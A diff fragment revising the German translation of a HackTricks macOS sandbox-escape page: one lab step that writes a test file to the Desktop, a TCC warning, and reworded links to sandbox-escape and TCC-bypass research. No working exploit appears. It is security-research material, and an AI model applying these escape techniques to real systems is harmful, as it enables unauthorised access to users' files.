-> Die App versucht, die Datei **`~/Desktop/del.txt`** zu **lesen**, was die **Sandbox nicht zulässt**.\
-> Erstelle dort eine Datei, da die App sie lesen kann, sobald die Sandbox umgangen wurde:
+> Die App versucht, die Datei **`~/Desktop/del.txt`** zu **lesen** , was die **Sandbox nicht zulässt**.\
+> Erstellen Sie dort eine Datei, denn sobald die Sandbox umgangen ist, kann sie gelesen werden:
 >
 > ```bash
 > echo "Sandbox Bypassed" > ~/Desktop/del.txt
@@ -522,17 +522,17 @@ Sandbox Bypassed!
 Process 2517 exited with status = 0 (0x00000000)
 ```
 
-> [!WARNING] > **Auch wenn die Sandbox umgangen wurde, wird TCC den Benutzer fragen, ob er dem Prozess erlauben möchte, Dateien vom Schreibtisch zu lesen**
+> [!WARNING] > **Selbst bei umgangener Sandbox fragt TCC** den Benutzer, ob er dem Prozess den Zugriff auf Dateien auf dem Schreibtisch erlauben möchte
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
-- [1] [Jonathan Levin - Die Apple-Sandbox: Tiefer im Sumpf (HITB GSEC 2016-Folien)](http://newosxbook.com/files/HITSB.pdf)
-- [2] [Saagar Jha - Sandbox-Ausbruch aus dem Mac App Store](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
-- [3] [Jonathan Levin - Die Apple-Sandbox: Tiefer im Sumpf (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
-- [4] [Mickey Jin - Eine neue Ära der macOS-Sandbox-Ausbrüche](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (unquarantined drops via XPC services: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
-- [5] [The Eclectic Light Company - Erläuterung: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
-- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): macOS-TCC-Bypass mit Telegram per DyLib Injection (Teil 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
-- [7] [Der Apple-Sandbox durch Starten einer ausführbaren Datei entkommen](https://wts.dev/posts/sandbox-spawnattrs-escape/)
-- [8] [Siguza - sandbox-exec, aber für integrierte Profile](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
+- [1] [Jonathan Levin – The Apple Sandbox: Deeper into the Quagmire (HITB GSEC 2016-Folien)](http://newosxbook.com/files/HITSB.pdf)
+- [2] [Saagar Jha – Mac App Store Sandbox Escape](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
+- [3] [Jonathan Levin – Die Apple-Sandbox: Tiefer im Sumpf (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
+- [4] [Mickey Jin – A New Era of macOS Sandbox Escapes](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (nicht quarantänisierte Ablagen über XPC-Dienste: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
+- [5] [The Eclectic Light Company – Erklärung: Quarantäne](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
+- [6] [Vicarius vSociety – CVE-2023-26818 (Sandbox): macOS-TCC-Umgehung mit Telegram per DyLib-Injection (Teil 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
+- [7] [Die Apple-Sandbox durch das Starten einer ausführbaren Datei umgehen](https://wts.dev/posts/sandbox-spawnattrs-escape/)
+- [8] [Siguza – sandbox-exec, aber für integrierte Profile](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
